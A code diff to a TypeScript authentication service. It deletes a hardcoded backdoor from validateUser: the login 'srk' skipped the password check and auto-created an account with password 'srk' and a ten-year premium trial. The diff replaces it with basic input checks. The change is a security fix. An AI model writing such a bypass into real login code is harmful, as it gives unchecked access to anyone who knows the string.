@@ -16,24 +16,7 @@ export class AuthService {
   ) {}
 
   async validateUser(email: string, pass: string, ipAddress?: string, force?: boolean): Promise<any> {
-    // Check if it's the admin 'srk' login
-    if (email === 'srk') {
-      let user = await this.usersService.findOne('srk@ipgenz.com');
-      if (!user) {
-        const salt = await bcrypt.genSalt();
-        const passwordHash = await bcrypt.hash('srk', salt);
-        user = await this.prisma.user.create({
-          data: {
-            email: 'srk@ipgenz.com',
-            passwordHash,
-            isPremiumTrial: true,
-            trialExpiry: new Date(Date.now() + 3650 * 24 * 3600 * 1000), // 10 years
-          } as any
-        });
-      }
-      const { passwordHash, trialPassword, ...result } = user;
-      return result;
-    }
+    if (!email || !pass || typeof email !== 'string' || typeof pass !== 'string') return null;
 
     // Check if it's a 15-digit trial login
     if (email.length === 15 && /^\d+$/.test(email)) {
